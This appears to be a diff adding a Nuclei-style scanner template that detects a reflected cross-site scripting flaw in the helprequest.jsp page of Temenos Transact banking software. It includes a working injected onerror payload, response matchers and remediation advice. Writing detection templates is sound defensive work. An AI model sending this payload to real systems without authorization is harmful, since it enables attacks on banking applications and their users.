@@ -1,0 +1,34 @@
+id: temenos-transact-xss
+name: Temenos Transact - Cross-Site Scripting
+author: qotoz
+severity: high
+description: Multiple vulnerabilities in Temenos Transact (formerly T24) that allows multiple reflected cross-site scripting (XSS) attacks.
+tags:
+- temenos
+- transact
+- xss
+- vuln
+- nuclei
+references:
+- https://www.qotoz.com/posts/Temenos-Transact-XSS-CVE/
+info:
+  remediation: 'Update Temenos Transact to a patched version that properly sanitizes the url parameter in helprequest.jsp and encodes output to prevent XSS attacks.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /jsps/helprequest.jsp?url=%27)%22+onerror=%22confirm(%27document.domain%27)%22
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - setupHelp('')" onerror="confirm('document.domain')
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
